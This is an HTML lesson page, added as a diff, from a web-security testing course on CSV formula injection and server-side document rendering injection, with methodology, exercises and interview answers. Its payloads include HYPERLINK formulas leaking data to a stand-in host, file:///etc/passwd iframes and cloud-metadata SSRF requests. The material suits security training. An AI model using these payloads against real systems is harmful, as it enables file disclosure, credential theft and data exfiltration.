@@ -1,0 +1,318 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>7.16 · WSTG-INPV-20/26 · CSV &amp; document rendering injection</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 7 · Injection</a>
+  <span>›</span><span>Lesson 7.16</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 7 · Injection · Lesson 7.16 · WSTG-INPV-20 + 26</p>
+<h1>CSV &amp; document rendering injection</h1>
+<p class="subtitle">Your input becomes a formula in someone's spreadsheet, or markup in a server-rendered PDF.</p>
+<div class="meta">
+  <span><b>Time</b> ~45 min</span>
+  <span><b>You'll be able to</b> trigger formula injection in a CSV export and reach local files / internal services through a server-side document renderer</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/11-Injection/12-CSV_Injection/">WSTG CSV Injection</a> + <a href="https://wstg.owasp.org/latest/11-Injection/14-Server-side_Document_Rendering_Injection/">Server-side Document Rendering Injection</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> both bugs are about input that isn't dangerous <em>on the web page</em> but becomes dangerous somewhere else — a finance analyst's Excel, or the headless browser that renders an invoice PDF. CSV injection is a classic "export to Excel" finding on admin and reporting panels. Document rendering injection is a modern SSRF/LFI vector hiding behind "download as PDF" and link-preview features — high severity when the renderer reads <code>file:///etc/passwd</code> or hits cloud metadata.
+  <strong>Interviews:</strong> "Where does user input end up besides the web page?" is the lateral-thinking question these answer.
+  <strong>OSCP / engagements:</strong> a PDF generator that runs your HTML/JS is a direct line to local file read and internal network access.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (7.8 &amp; 11.1)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In SSRF (7.8) you made the server fetch a URL you chose. How is a "download as PDF" feature a hidden SSRF surface?</li>
+    <li>In XSS (11.1) a payload ran in a browser. Which browser runs the payload when a server renders HTML to PDF?</li>
+    <li>Why is an input that looks totally safe in the web response still a finding if it's exported to CSV?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. The renderer is a server-side HTTP client — give it a URL (or a resource reference) and it fetches, so the same SSRF logic applies. 2. A headless browser (often Chrome/Skia) running on the <em>server</em>, with the server's network position and sometimes its session. 3. Because the danger is deferred: the value is inert as HTML but becomes a live formula when a spreadsheet program opens the file — the victim is whoever opens the export.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: dangerous somewhere other than the page</h2>
+<p>Most injection fires where the input lands. These two fire <em>downstream</em>. <strong>CSV (formula) injection</strong> (11.20) exploits the fact that spreadsheet programs treat a cell starting with <code>=</code>, <code>+</code>, <code>-</code> or <code>@</code> as a formula. If an app exports user-controlled data to CSV, your value is inert in the browser but becomes executable the moment an admin or analyst opens the file in Excel or LibreOffice — a deferred attack whose victim is the person opening the export. <strong>Server-side document rendering injection</strong> (11.26) exploits features that turn your input into a document — HTML-to-PDF, screenshot/thumbnail, office conversion, SVG, XSLT. The rendering engine (often a headless browser) can load external resources, read local files, reach internal services and sometimes run JavaScript, all from the server's network position. One bug attacks the recipient's spreadsheet; the other attacks the server's renderer. The shared lesson: follow your input past the response to wherever it's finally interpreted.</p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every target.</p>
+<div class="method">
+  <div class="mhead">Test CSV &amp; document rendering injection — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Determine whether user-controlled input exported to CSV is treated as a formula when the file is opened, and whether input passed to a server-side renderer can load external resources, read local files, reach internal services, or execute code.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>CSV: any "export", "download CSV/Excel" or report feature fed by fields you control (names, comments, addresses). Document rendering: PDF export, print views, emailed invoices, server-generated link previews, screenshot/thumbnail features, and SVG or office-document uploads — any place a field lands in a generated document. Identify the renderer: PDF metadata (<code>exiftool</code>, <code>pdfinfo</code>) often shows <code>Skia/PDF</code> (headless Chrome) or names <code>wkhtmltopdf</code>.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>CSV: put a benign formula in a field that reaches the export — <code>=1+1</code> — then open the file and see if the cell shows <code>2</code>. Document rendering: submit simple markup such as <code>&lt;b&gt;bold&lt;/b&gt;</code> and see whether the generated document renders it formatted (HTML is interpreted) rather than as literal text.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>CSV: try the other lead characters (<code>+ - @</code>, tab, CR/LF, full-width <code>＝</code>), a hyperlink formula <code>=HYPERLINK("http://you.example/leak?x=1","click")</code>, and a cell-breakout where a separator starts a new dangerous cell. Document rendering: one payload at a time — an external <code>&lt;img&gt;</code> callback to confirm fetching, <code>&lt;iframe src="file:///etc/passwd"&gt;</code> for local file read, an internal URL or cloud-metadata address for SSRF, and a <code>&lt;script&gt;</code> if JS runs; for SVG try <code>&lt;image href="file:///etc/passwd"&gt;</code>, for XSLT probe the processor.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>CSV: open the export in the actual spreadsheet app, in an isolated VM, and show the formula computed (the cell shows <code>2</code>, or your callback fired). Document rendering: show the local file content or internal response appearing in the document, or your out-of-band callback hitting from the server's IP. Capture the input, the file/document, and any callback. A payload that renders as literal text is not a finding for that sink.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>CSV: a field that is already prefixed or quoted so the formula never triggers; a locale where the separator differs; an app that neutralises on export but Excel re-activates after save-and-reopen (check both). Rendering: markup that is HTML-encoded and shown literally; a renderer sandboxed from the filesystem and network; a callback that was triggered by something other than your payload.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>CSV: every exported field is neutralised (safe prefix / quoting) and stays neutral after an Excel save-and-reopen. Rendering: the engine shows your markup as literal text, can't read files or reach the network, and runs no script. You tried the lead characters / breakout and the resource, file, SSRF and script payloads with no effect. Then record both vectors as tested and sound.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>CSV injection can run commands or exfiltrate data on the machine of whoever opens the export — often a privileged finance or admin user — and plant phishing links in a trusted report. Document rendering injection is server-side: local file disclosure, SSRF into the internal network and cloud metadata (credential theft), and sometimes RCE via the engine — high-to-critical, and especially sharp because it runs with the server's trust.</div></div>
+</div>
+
+<h2><span class="num">03</span>The payloads</h2>
+<p>CSV injection is about the first character of a cell; document rendering is about what the engine will fetch or run. Two short reference tables:</p>
+<table>
+  <thead><tr><th>CSV lead character / payload</th><th>Effect when opened in a spreadsheet</th></tr></thead>
+  <tbody>
+    <tr><td><code>=1+1</code> &nbsp;/&nbsp; <code>+1+1</code> &nbsp;/&nbsp; <code>-1+1</code> &nbsp;/&nbsp; <code>@SUM(1,1)</code></td><td>benign detection — cell computes a value instead of showing text</td></tr>
+    <tr><td><code>=HYPERLINK("http://you.example/leak?x=1","click")</code></td><td>plants a clickable exfiltration/phishing link in the report</td></tr>
+    <tr><td>tab / CR / LF then <code>=…</code>, or full-width <code>＝1+1</code></td><td>bypasses naïve "starts with <code>=</code>" filters</td></tr>
+    <tr><td>separator breakout: <code>…,=1+1</code></td><td>starts a new cell whose first character is dangerous</td></tr>
+  </tbody>
+</table>
+<table>
+  <thead><tr><th>Document-rendering payload</th><th>What it proves</th></tr></thead>
+  <tbody>
+    <tr><td><code>&lt;img src="https://you.example/x.png"&gt;</code></td><td>external fetch — confirms rendering + reveals the server's IP/User-Agent</td></tr>
+    <tr><td><code>&lt;iframe src="file:///etc/passwd"&gt;</code></td><td>local file read (<code>file:///c:/windows/win.ini</code> on Windows)</td></tr>
+    <tr><td><code>&lt;img src="http://169.254.169.254/latest/meta-data/"&gt;</code></td><td>SSRF to cloud metadata — credential theft</td></tr>
+    <tr><td><code>&lt;script&gt;document.write(navigator.userAgent)&lt;/script&gt;</code></td><td>JavaScript execution in the server's headless browser</td></tr>
+  </tbody>
+</table>
+<p class="muted">WSTG recommends benign CSV detection payloads (<code>=1+1</code> computing to <code>2</code>) against a host you control, and warns that Excel can strip escaping on save-and-reopen — so test that regression. For rendering, it says to send one payload at a time and to fingerprint the engine first (<code>Skia/PDF</code> = headless Chrome). It does not endorse DDE/command-exec payloads in testing, and neither do we — stick to the detection and file/SSRF proofs.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="CSV injection fires in the recipient's spreadsheet; document rendering fires in the server's renderer">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">Two downstream sinks — follow the input past the page</text>
+
+  <g>
+    <rect x="240" y="36" width="160" height="38" rx="6" fill="var(--accent)" opacity="0.12" stroke="var(--accent)"/>
+    <text x="320" y="54" text-anchor="middle" font-weight="700">Your input</text>
+    <text x="320" y="69" text-anchor="middle" fill="var(--muted)" font-size="10">a name / comment field</text>
+  </g>
+  <line x1="320" y1="74" x2="150" y2="100" stroke="var(--rule)"/>
+  <line x1="320" y1="74" x2="490" y2="100" stroke="var(--rule)"/>
+
+  <g>
+    <rect x="30" y="102" width="250" height="150" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="155" y="121" text-anchor="middle" font-weight="700">CSV injection (11.20)</text>
+    <text x="155" y="140" text-anchor="middle" fill="var(--muted)" font-size="10.5">export → analyst opens in Excel</text>
+    <rect x="50" y="150" width="210" height="26" rx="4" fill="var(--code-bg)" stroke="var(--rule)"/>
+    <text x="60" y="167" font-family="var(--mono)" font-size="10">=HYPERLINK("http://you/leak")</text>
+    <text x="155" y="196" text-anchor="middle" fill="var(--muted)" font-size="10.5">inert on the page,</text>
+    <text x="155" y="210" text-anchor="middle" fill="var(--muted)" font-size="10.5">LIVE when the file opens</text>
+    <text x="155" y="232" text-anchor="middle" fill="var(--bad)" font-weight="700" font-size="11">victim = whoever opens it</text>
+  </g>
+
+  <g>
+    <rect x="360" y="102" width="250" height="150" rx="6" fill="none" stroke="var(--accent)" opacity="0.7"/>
+    <text x="485" y="121" text-anchor="middle" font-weight="700">Doc rendering (11.26)</text>
+    <text x="485" y="140" text-anchor="middle" fill="var(--muted)" font-size="10.5">"download PDF" → headless browser</text>
+    <rect x="380" y="150" width="210" height="26" rx="4" fill="var(--code-bg)" stroke="var(--rule)"/>
+    <text x="390" y="167" font-family="var(--mono)" font-size="9.5">&lt;iframe src=file:///etc/passwd&gt;</text>
+    <text x="485" y="196" text-anchor="middle" fill="var(--muted)" font-size="10.5">runs on the SERVER,</text>
+    <text x="485" y="210" text-anchor="middle" fill="var(--muted)" font-size="10.5">with its network + files</text>
+    <text x="485" y="232" text-anchor="middle" fill="var(--bad)" font-weight="700" font-size="11">LFI · SSRF · maybe RCE</text>
+  </g>
+
+  <rect x="30" y="264" width="580" height="26" rx="5" fill="var(--rule)" opacity="0.18" stroke="var(--rule)"/>
+  <text x="320" y="281" text-anchor="middle" fill="var(--muted)" font-size="10.5">confirm in the real sink: open the CSV in Excel (isolated VM) / read the file or callback from the renderer</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — CSV formula &amp; a PDF renderer, locally</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Neither PortSwigger nor TryHackMe has a dedicated lab for these, so practise locally. For CSV, any app with an export works — Juice Shop's data-export and many admin panels — plus a throwaway spreadsheet opened in an <em>isolated VM</em>. For document rendering, stand up a small HTML-to-PDF service in <code>wsl</code> (e.g. a Node app using a headless-Chrome or <code>wkhtmltopdf</code> library) and feed it fields. Payloads are shown as text; run file/SSRF payloads only against your own lab.</p></div>
+
+<ol class="steps">
+  <li><b>CSV — plant a benign detection formula (beat 3)</b>
+<pre><code><span class="c"># put a formula where a text field would normally go; here a profile "name"</span>
+curl.exe -s http://localhost:3000/api/profile -X PUT -H "Content-Type: application/json" --data "{\"name\":\"=1+1\"}"</code></pre>
+<p class="explain">You're seeding the value that the export will later contain. <code>=1+1</code> is harmless but unambiguous — if the exported cell shows <code>2</code>, the spreadsheet treated your text as a formula. Keep to benign math while detecting.</p></li>
+
+  <li><b>CSV — export and open in an isolated VM (beat 5)</b>
+<pre><code><span class="c"># trigger the export, then open the file in Excel/LibreOffice in a throwaway VM</span>
+curl.exe -s -o export.csv http://localhost:3000/api/export</code></pre>
+<p class="explain">Open <code>export.csv</code> in a disposable VM. If the cell renders <code>2</code> (or the formula bar shows <code>=1+1</code>), that's confirmed formula injection. Never open an untrusted CSV with live formulas on your own machine — the whole point is that it executes.</p></li>
+
+  <li><b>CSV — escalate to a data-exfil hyperlink</b>
+<pre><code><span class="c"># a HYPERLINK formula plants a clickable exfil/phishing link in the trusted report</span>
+=HYPERLINK("http://you.example/leak?u=1","Click to verify")</code></pre>
+<p class="explain">This shows real impact without destructive payloads: a finance user clicking the link in the report leaks to your host. Also test the bypasses — a leading tab or full-width <code>＝</code> defeats a naïve "starts with <code>=</code>" filter — and re-save in Excel to check the neutralisation regression.</p></li>
+
+  <li><b>Rendering — confirm HTML is interpreted (beat 3)</b>
+<pre><code><span class="c"># submit simple markup into a field that lands in the generated PDF</span>
+curl.exe -s http://localhost:8080/invoice -X POST --data "customer=&lt;b&gt;bold&lt;/b&gt;"</code></pre>
+<p class="explain">If the PDF shows <b>bold</b> formatted rather than the literal tag, the renderer interprets HTML — the door is open. First fingerprint the engine: run <code>pdfinfo</code>/<code>exiftool</code> on the PDF and look for <code>Skia/PDF</code> (headless Chrome) or <code>wkhtmltopdf</code>.</p></li>
+
+  <li><b>Rendering — reach a local file / internal service</b>
+<pre><code><span class="c"># one payload at a time: external callback, then file read, then SSRF</span>
+customer=&lt;img src="https://you.example/ping.png"&gt;
+customer=&lt;iframe src="file:///etc/passwd" width="800" height="600"&gt;&lt;/iframe&gt;
+customer=&lt;img src="http://169.254.169.254/latest/meta-data/"&gt;</code></pre>
+<p class="explain">The <code>&lt;img&gt;</code> callback firing from the server's IP confirms server-side fetching. The <code>file://</code> iframe pulls <code>/etc/passwd</code> into the PDF — local file read. The metadata URL is SSRF into the cloud — potential credential theft. Send them singly so you know which one worked.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You confirmed a CSV cell computes a formula and planted an exfil hyperlink, and you made the PDF renderer fetch an external resource and read a local file. If the export had neutralised every field (and stayed neutral after an Excel re-save) and the renderer had shown your markup as literal text with no file/network access, you'd write "tested, not vulnerable". Here it didn't — document the input, the opened CSV, the rendered PDF and any callback in the TCS template, rating the rendering SSRF/LFI high.</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the payload</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model="=HYPERLINK(&quot;http://you.example/leak?x=1&quot;,&quot;click&quot;)">
+    <p class="task-text"><b>1.</b> Write a CSV formula-injection payload that plants a clickable data-exfiltration link in an export.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"^\\s*=|^=|=HYPERLINK", "ok":"Starts with = so it's a formula", "miss":"Start the cell with = so it's treated as a formula"},
+        {"re":"HYPERLINK", "ok":"Uses the HYPERLINK function", "miss":"Use the HYPERLINK() function"},
+        {"re":"https?://", "ok":"Points at a host you control", "miss":"Point the link at a URL you control"} ]
+    </script>
+    <p class="model-note">Also test a leading tab or full-width <code>＝</code> to beat naïve filters.</p>
+  </div>
+  <div class="task" data-model='&lt;iframe src="file:///etc/passwd" width="800" height="600"&gt;&lt;/iframe&gt;'>
+    <p class="task-text"><b>2.</b> Write a document-rendering payload that reads a local file through the renderer.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"iframe|img|embed|object", "ok":"Uses a resource-loading tag", "miss":"Use a tag that loads a resource (iframe/img)"},
+        {"re":"file://", "ok":"Targets a local file via file://", "miss":"Use the file:// scheme"},
+        {"re":"etc/passwd|win\\.ini", "ok":"Reads a known file", "miss":"Point it at /etc/passwd (or c:/windows/win.ini)"} ]
+    </script>
+    <p class="model-note">On Windows target <code>file:///c:/windows/win.ini</code> instead.</p>
+  </div>
+  <div class="task" data-model='&lt;img src="http://169.254.169.254/latest/meta-data/"&gt;'>
+    <p class="task-text"><b>3.</b> Write a rendering payload that proves SSRF to the cloud metadata endpoint.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"img|iframe|src=", "ok":"Loads a remote resource", "miss":"Use a tag/attribute that fetches a URL (img src)"},
+        {"re":"169\\.254\\.169\\.254|metadata", "ok":"Targets the metadata endpoint", "miss":"Point it at 169.254.169.254 (cloud metadata)"},
+        {"re":"http://", "ok":"Uses an http URL", "miss":"Use an http:// URL for the internal fetch"} ]
+    </script>
+    <p class="model-note">A hit from the server's IP is SSRF; metadata often leaks temporary credentials.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="2">
+    <p class="q-text">1. Why is <code>=1+1</code> in an exported CSV a problem when it's harmless on the web page?</p>
+    <ol class="q-options">
+      <li>It slows the web server down</li>
+      <li>A spreadsheet program treats a cell starting with <code>=</code> as a formula and executes it on open</li>
+      <li>It corrupts the database</li>
+      <li>It changes the page's character encoding</li>
+    </ol>
+    <div class="q-explain">The danger is deferred to the spreadsheet: lead characters <code>= + - @</code> make the cell a formula, so the victim is whoever opens the export.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">2. Which browser runs a <code>&lt;script&gt;</code> payload in an HTML-to-PDF renderer?</p>
+    <ol class="q-options">
+      <li>The victim's browser, later</li>
+      <li>No browser — PDFs can't run script</li>
+      <li>A headless browser on the server, with the server's network position</li>
+      <li>Only Internet Explorer</li>
+    </ol>
+    <div class="q-explain">Many renderers are headless Chrome. The script runs server-side, which is why this reaches local files and internal services, not just the client.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">3. Why must you open a test CSV in an <em>isolated VM</em>?</p>
+    <ol class="q-options">
+      <li>Because the whole point is that the formula executes — you don't want it running on your own machine</li>
+      <li>Because CSV files are too large for a normal PC</li>
+      <li>Because Excel refuses to open files outside a VM</li>
+      <li>Because the VM encrypts the formula</li>
+    </ol>
+    <div class="q-explain">Confirming the bug means letting a live formula run; do that in a throwaway environment so a real payload can't harm your host.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">4. A field in the PDF shows the literal text <code>&lt;b&gt;bold&lt;/b&gt;</code>. What does that mean for rendering injection?</p>
+    <ol class="q-options">
+      <li>The server has been compromised</li>
+      <li>SSRF is confirmed</li>
+      <li>A local file was read</li>
+      <li>The markup was encoded, not interpreted — this sink isn't injectable</li>
+    </ol>
+    <div class="q-explain">If the tag appears literally, the renderer treated it as text. You need it to render formatted before file/SSRF payloads have any chance.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. Which CSV trick bypasses a naïve "cell must not start with <code>=</code>" filter?</p>
+    <ol class="q-options">
+      <li>Base64-encoding the whole cell</li>
+      <li>A leading tab/CR/LF or a full-width <code>＝</code> before the formula</li>
+      <li>Writing the formula in uppercase</li>
+      <li>Adding a trailing semicolon</li>
+    </ol>
+    <div class="q-explain">Spreadsheets still parse the formula after leading whitespace/newlines or when the equals sign is a full-width look-alike, so a simple prefix check misses them.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">6. <span class="muted">(from 7.8)</span> Why is "download as PDF" an SSRF surface?</p>
+    <ol class="q-options">
+      <li>Because PDFs are always public</li>
+      <li>Because the client fetches the PDF from a CDN</li>
+      <li>Because the renderer is a server-side HTTP client — give it a URL/resource and it fetches from the server's network</li>
+      <li>Because PDFs can contain SQL</li>
+    </ol>
+    <div class="q-explain">Same logic as classic SSRF: the renderer fetches resources server-side, so an internal URL or metadata address reaches places the client never could.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">7. <span class="muted">(from 11.1)</span> How is document-rendering injection different from reflected XSS?</p>
+    <ol class="q-options">
+      <li>The HTML runs in a headless browser on the server, not in the victim's browser</li>
+      <li>It cannot run JavaScript at all</li>
+      <li>It only affects the database</li>
+      <li>There is no difference</li>
+    </ol>
+    <div class="q-explain">Both inject HTML/JS, but the execution context differs: rendering injection runs server-side with the server's files and network, which is what makes it an LFI/SSRF vector rather than a client-only issue.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is CSV / formula injection?</p>
+  <p class="ivsay">"It's when an app exports user-controlled data to CSV and a cell begins with a formula trigger — <code>=</code>, <code>+</code>, <code>-</code> or <code>@</code>. The value is harmless as text on the web page, but when someone opens the export in Excel or LibreOffice the spreadsheet runs it as a formula. So it's a deferred attack: the victim is whoever opens the file, often a finance or admin user, and the payload can exfiltrate data or, with legacy features, run commands."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test both of these?</p>
+  <p class="ivsay">"For CSV I seed a benign formula like <code>=1+1</code> into a field that reaches the export, trigger the download, and open it in a spreadsheet in an isolated VM — if the cell computes, it's confirmed. Then I try a HYPERLINK exfil and the filter bypasses, and I re-save in Excel to check the neutralisation regression. For document rendering I first confirm HTML is interpreted with <code>&lt;b&gt;</code>, fingerprint the engine from the PDF metadata, then send one payload at a time — an external img callback, a <code>file://</code> iframe, a metadata URL, a script — to prove fetch, file read, SSRF or JS execution."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">Your payload shows up as literal text. CSV and rendering — is it a finding?</p>
+  <p class="ivsay">"For rendering, literal text means the markup was encoded and not interpreted — not a finding for that sink. For CSV it's subtler: literal text on the web page is <em>expected</em> and proves nothing; the real test is opening the exported file, because neutralisation can be absent there, or present but undone by Excel on save-and-reopen. So the discriminator is always the downstream sink — the opened spreadsheet or the generated document — never the web response."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How are these fixed?</p>
+  <p class="ivsay">"For CSV, ensure no cell begins with a formula trigger — prefix risky cells, quote them, and validate the mitigation in the spreadsheet apps the client actually uses, since Excel can strip escaping. For document rendering, treat the renderer as untrusted input processing: escape user HTML, disable JavaScript and external resource loading in the engine, block <code>file://</code> and internal addresses, run it sandboxed with no network to internal services, and keep the engine patched. Both come down to not letting raw user input reach a powerful downstream interpreter."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">An invoice-PDF feature reflects a customer name into the document. Walk me through it.</p>
+  <p class="ivsay">"I set the name to <code>&lt;b&gt;x&lt;/b&gt;</code> and generate the invoice; if it's bold, HTML is interpreted. I fingerprint the engine from the PDF metadata, then send an external <code>&lt;img&gt;</code> and watch my server — a hit from the app's IP proves server-side fetching. Then a <code>file:///etc/passwd</code> iframe to pull a local file into the PDF, and a <code>169.254.169.254</code> metadata URL to test cloud SSRF. I report it as server-side document rendering injection leading to LFI and SSRF, high-to-critical, with the rendered PDF and the callback as evidence, and recommend disabling external/file loading in the renderer."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#injection">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Find an export feature on a lab app, seed <code>=1+1</code>, and paste a screenshot of the opened CSV showing the computed cell (from a VM). If you stand up a PDF service, send me the metadata-engine string and the rendered page — we'll decide severity and write both as TCS findings.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/11-Injection/12-CSV_Injection/">WSTG CSV Injection</a> and <a href="https://wstg.owasp.org/latest/11-Injection/14-Server-side_Document_Rendering_Injection/">Server-side Document Rendering Injection</a>. ~12 minutes. Read the CSV benign-detection list and the Excel save-reopen regression note, and the rendering page's engine-fingerprinting and one-payload-at-a-time file/SSRF section.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="muted" style="margin:.25rem 0;">Neither PortSwigger Academy nor TryHackMe has a dedicated room for CSV injection or server-side document rendering injection. Practise locally: seed a benign <code>=1+1</code> in any app's CSV/Excel export and open it in an isolated VM; and stand up a small HTML-to-PDF service in WSL (headless-Chrome or <code>wkhtmltopdf</code>) to try the <code>&lt;img&gt;</code> callback, <code>file://</code> and metadata-SSRF payloads safely.</p>
+</div>
+
+<div class="next">
+  <a href="0015-prototype-pollution.html">← 7.15 · Prototype pollution</a>
+  <a href="0017-parser-tricks-unicode-json-differentials.html">Next: 7.17 · Parser tricks: Unicode and JSON differentials →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
